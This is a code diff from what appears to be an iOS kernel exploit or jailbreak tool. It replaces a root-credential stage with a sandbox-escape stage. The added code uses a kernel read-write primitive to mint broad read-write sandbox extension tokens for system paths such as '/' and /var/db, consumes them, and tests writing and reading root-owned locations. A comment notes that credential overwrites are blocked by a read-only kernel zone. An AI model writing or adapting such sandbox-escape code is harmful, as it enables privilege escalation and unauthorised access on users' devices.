@@ -45,6 +45,56 @@ static NSString *RootHex(uint64_t value)
     return [NSString stringWithFormat:@"0x%016llx", value];
 }
 
+
+// Strategy: cred is in XNU's RO zone (zalloc_ro / ZC_READONLY) on iOS 27, so
+// the ANE write carrier cannot touch it (write -> permission fault -> panic).
+// This pass only exercises the sandbox-extension route: issue wide read-write
+// tokens and confirm what uid 501 can reach with them.
+static NSArray<NSString *> *ApplySandboxAccess(void)
+{
+    NSMutableArray<NSString *> *out = [NSMutableArray array];
+    NSString *failure = nil;
+    NSDictionary<NSString *, NSString *> *tokens = krw_sandbox_issue_tokens(
+        @[@"/", @"/private/var", @"/var/db", @"/Library", @"/System/Library"],
+        NULL, &failure);
+    if (!tokens.count) {
+        [out addObject:[NSString stringWithFormat:@"SANDBOX tokens: none (%@)",
+            failure ?: @"unknown"]];
+        return out;
+    }
+    for (NSString *path in tokens) {
+        int64_t handle = sandbox_extension_consume(tokens[path].UTF8String);
+        [out addObject:[NSString stringWithFormat:@"SANDBOX %@ handle=%lld",
+            path, handle]];
+    }
+
+    errno = 0;
+    DIR *dir = opendir("/var/db");
+    int e = errno;
+    int n = 0;
+    if (dir) { while (readdir(dir)) n++; closedir(dir); }
+    [out addObject:[NSString stringWithFormat:@"SANDBOX opendir /var/db -> %s entries=%d errno=%d",
+        dir ? "ok" : "fail", n, e]];
+
+    errno = 0;
+    int fd = open("/var/db/.terminus_probe", O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    e = errno;
+    [out addObject:[NSString stringWithFormat:@"SANDBOX write /var/db -> fd=%d errno=%d (%s)",
+        fd, e, strerror(e)]];
+    if (fd >= 0) close(fd);
+
+    // A world-readable root file to prove reads work with the token.
+    errno = 0;
+    int rf = open("/var/db/timezone/localtime", O_RDONLY);
+    e = errno;
+    char b[32] = {0};
+    ssize_t rn = rf >= 0 ? read(rf, b, sizeof b) : -1;
+    if (rf >= 0) close(rf);
+    [out addObject:[NSString stringWithFormat:
+        @"SANDBOX read /var/db/timezone/localtime -> fd=%d n=%zd errno=%d", rf, rn, e]];
+    return out;
+}
+
 static NSArray<NSString *> *ApplyRootCredentials(void)
 {
     NSMutableArray<NSString *> *out = [NSMutableArray array];
@@ -439,8 +489,8 @@ static NSString *SystemValue(const char *name)
         [self append:[NSString stringWithFormat:
             @"Kernel base: %#llx\nKernel slide: %#llx\nCapabilities: %#llx",
             info.kernelBase, info.kernelSlide, info.capabilities]];
-        [self appendStage:@"3/3  root"];
-        for (NSString *line in ApplyRootCredentials()) [self append:line];
+        [self appendStage:@"3/3  sandbox"];
+        for (NSString *line in ApplySandboxAccess()) [self append:line];
         [self finish:KRWStatusOK];
     });
 }
